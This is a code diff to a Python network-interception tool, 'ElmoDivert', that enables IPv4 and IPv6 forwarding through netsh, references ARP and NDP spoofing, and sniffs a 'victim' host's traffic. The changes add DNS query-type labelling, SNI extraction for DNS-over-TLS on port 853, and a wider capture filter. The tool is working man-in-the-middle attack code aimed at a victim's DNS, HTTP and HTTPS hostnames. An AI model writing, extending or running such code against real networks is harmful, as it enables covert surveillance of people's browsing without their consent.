@@ -59,6 +59,27 @@ def _read_proc_file(path_str: str) -> str | None:
         return None
 
 
+_DNS_QTYPES = {
+    1: 'A',
+    2: 'NS',
+    5: 'CNAME',
+    12: 'PTR',
+    15: 'MX',
+    16: 'TXT',
+    28: 'AAAA',
+    33: 'SRV',
+    64: 'SVCB',
+    65: 'HTTPS',
+}
+
+_WIN_ENABLED_WORDS = ('enabled', 'aktiviert', 'activé', 'habilitado', 'habilitada')
+
+
+def _is_forwarding_word_enabled(text: str) -> bool:
+    low = (text or '').lower()
+    return any(w in low for w in _WIN_ENABLED_WORDS)
+
+
 def _pick_link_local_or_first(addrs):
     for a in addrs or []:
         if a.lower().startswith('fe80:'):
@@ -200,14 +221,35 @@ class ElmoDivert:
                 capture_output=True, text=True, check=False, **_no_window_kwargs()
             )
             if result.returncode == 0:
-                if "Forwarding" in result.stdout and "enabled" in result.stdout.lower():
-                    interface_enabled = True
+                for line in result.stdout.splitlines():
+                    low = line.lower()
+                    if ('forwarding' in low or 'weiterleitung' in low or 'transfert' in low or 'reenv' in low) and _is_forwarding_word_enabled(low):
+                        interface_enabled = True
+                        break
         except Exception as e:
-            print(f"[Check] netsh interface check failed: {e}")
+            print(f"[Check] netsh ipv4 interface check failed: {e}")
+
+        v6_enabled = False
+        try:
+            res6 = subprocess.run(
+                ['netsh', 'interface', 'ipv6', 'show', 'interface', f'"{interface}"'],
+                capture_output=True, text=True, check=False, **_no_window_kwargs()
+            )
+            if res6.returncode == 0:
+                for line in res6.stdout.splitlines():
+                    low = line.lower()
+                    if ('forwarding' in low or 'weiterleitung' in low or 'transfert' in low or 'reenv' in low) and _is_forwarding_word_enabled(low):
+                        v6_enabled = True
+                        break
+        except Exception as e:
+            print(f"[Check] netsh ipv6 interface check failed: {e}")
 
         status = registry_enabled and interface_enabled
-        print(f"[IP Forwarding Check] Registry: {'Enabled' if registry_enabled else 'Disabled'} | "
-              f"Interface '{interface}': {'Enabled' if interface_enabled else 'Disabled'}")
+        print(
+            f"[IP Forwarding Check] Registry: {'Enabled' if registry_enabled else 'Disabled'} | "
+            f"IPv4 '{interface}': {'Enabled' if interface_enabled else 'Disabled'} | "
+            f"IPv6 '{interface}': {'Enabled' if v6_enabled else 'Disabled'}"
+        )
 
         return status
 
@@ -289,9 +331,18 @@ class ElmoDivert:
                 ['netsh', 'interface', 'ipv4', 'set', 'interface', f'"{interface}"', 'forwarding=enabled'],
                 check=True, capture_output=True, **_no_window_kwargs()
             )
-            print(f"[2] Interface '{interface}' forwarding enabled")
+            print(f"[2] IPv4 interface '{interface}' forwarding enabled")
         except Exception as e:
-            print(f"[2] Failed to enable interface forwarding: {e}")
+            print(f"[2] Failed to enable IPv4 interface forwarding: {e}")
+
+        try:
+            subprocess.run(
+                ['netsh', 'interface', 'ipv6', 'set', 'interface', f'"{interface}"', 'forwarding=enabled'],
+                check=True, capture_output=True, **_no_window_kwargs()
+            )
+            print(f"[3] IPv6 interface '{interface}' forwarding enabled")
+        except Exception as e:
+            print(f"[3] Failed to enable IPv6 interface forwarding: {e}")
 
         time.sleep(0.5)
         if ElmoDivert.is_ip_forwarding_enabled(interface):
@@ -347,9 +398,18 @@ class ElmoDivert:
                 ['netsh', 'interface', 'ipv4', 'set', 'interface', f'"{interface}"', 'forwarding=disabled'],
                 check=True, capture_output=True, **_no_window_kwargs()
             )
-            print(f"[2] Interface '{interface}' forwarding disabled")
+            print(f"[2] IPv4 interface '{interface}' forwarding disabled")
         except Exception as e:
-            print(f"[2] Failed to disable interface forwarding: {e}")
+            print(f"[2] Failed to disable IPv4 interface forwarding: {e}")
+
+        try:
+            subprocess.run(
+                ['netsh', 'interface', 'ipv6', 'set', 'interface', f'"{interface}"', 'forwarding=disabled'],
+                check=True, capture_output=True, **_no_window_kwargs()
+            )
+            print(f"[3] IPv6 interface '{interface}' forwarding disabled")
+        except Exception as e:
+            print(f"[3] Failed to disable IPv6 interface forwarding: {e}")
 
     # ====================== ARP + NDP SPOOFING & RESTORE ======================
 
@@ -559,37 +619,50 @@ class ElmoDivert:
         hostname = None
         protocol = "UNKNOWN"
 
+        ip_layer = pkt[IP] if pkt.haslayer(IP) else (pkt[IPv6] if pkt.haslayer(IPv6) else None)
+        ip_ver = 'IPv6' if pkt.haslayer(IPv6) else ('IPv4' if pkt.haslayer(IP) else '')
+        ver_tag = f' ({ip_ver})' if ip_ver else ''
+
         if pkt.haslayer(DNS) and pkt[DNS].qd:
             try:
-                qname = pkt[DNSQR].qname.decode('utf-8', errors='ignore').rstrip('.')
+                qd = pkt[DNSQR]
+                qname = qd.qname.decode('utf-8', errors='ignore').rstrip('.')
                 if qname:
-                    hostname, protocol = qname, "DNS"
+                    qtype = getattr(qd, 'qtype', None)
+                    qtype_name = _DNS_QTYPES.get(qtype)
+                    if ip_ver and qtype_name:
+                        protocol = f"DNS ({ip_ver} · {qtype_name})"
+                    elif qtype_name:
+                        protocol = f"DNS ({qtype_name})"
+                    else:
+                        protocol = f"DNS{ver_tag}"
+                    hostname = qname
             except Exception:
                 pass
 
-        elif pkt.haslayer(TCP) and pkt[TCP].dport == 443:
+        elif pkt.haslayer(TCP) and pkt[TCP].dport in (443, 853):
             try:
+                dport = pkt[TCP].dport
                 payload = bytes(pkt[Raw].load) if pkt.haslayer(Raw) else bytes(pkt[TCP].payload)
                 if payload:
                     sni = self._extract_sni(payload)
-                    if not sni:
+                    if not sni and ip_layer is not None:
                         # Support both IPv4 and IPv6 multi-segment TLS ClientHello reassembly
-                        ip_layer = pkt[IP] if pkt.haslayer(IP) else (pkt[IPv6] if pkt.haslayer(IPv6) else None)
-                        if ip_layer is not None:
-                            flow_key = (ip_layer.src, pkt[TCP].sport, ip_layer.dst, pkt[TCP].dport)
-                            buf = self._tls_buffers.get(flow_key)
-                            if payload[0] == 0x16 and len(payload) >= 6 and payload[5] == 1:
-                                buf = bytearray(payload)
-                                self._tls_buffers[flow_key] = buf
-                            elif buf is not None:
-                                buf.extend(payload)
-                                sni = self._extract_sni(bytes(buf))
-                                if sni or len(buf) > 4096:
-                                    self._tls_buffers.pop(flow_key, None)
-                            if len(self._tls_buffers) > 128:
-                                self._tls_buffers.clear()
+                        flow_key = (ip_layer.src, pkt[TCP].sport, ip_layer.dst, dport)
+                        buf = self._tls_buffers.get(flow_key)
+                        if payload[0] == 0x16 and len(payload) >= 6 and payload[5] == 1:
+                            buf = bytearray(payload)
+                            self._tls_buffers[flow_key] = buf
+                        elif buf is not None:
+                            buf.extend(payload)
+                            sni = self._extract_sni(bytes(buf))
+                            if sni or len(buf) > 4096:
+                                self._tls_buffers.pop(flow_key, None)
+                        if len(self._tls_buffers) > 128:
+                            self._tls_buffers.clear()
                     if sni:
-                        hostname, protocol = sni, "HTTPS"
+                        base = "DoT" if dport == 853 else "HTTPS"
+                        hostname, protocol = sni, f"{base}{ver_tag}"
             except Exception:
                 pass
 
@@ -604,7 +677,7 @@ class ElmoDivert:
                     if host_line:
                         hostname = host_line.split(b':', 1)[1].strip().decode(errors='ignore')
                         if hostname:
-                            protocol = "HTTP"
+                            protocol = f"HTTP{ver_tag}"
             except Exception:
                 pass
 
@@ -627,8 +700,8 @@ class ElmoDivert:
         addresses are captured seamlessly.
         """
         if self.victim_mac and self.victim_mac.upper() != 'FF:FF:FF:FF:FF:FF':
-            return f"ether host {self.victim_mac.lower()} and (port 53 or port 443 or port 80)"
-        return f"host {self.victim_ip} and (port 53 or port 443 or port 80)"
+            return f"ether host {self.victim_mac.lower()} and (port 53 or port 443 or port 80 or port 853)"
+        return f"host {self.victim_ip} and (port 53 or port 443 or port 80 or port 853)"
 
     def _capture_worker(self):
         filter_str = self._build_capture_filter()
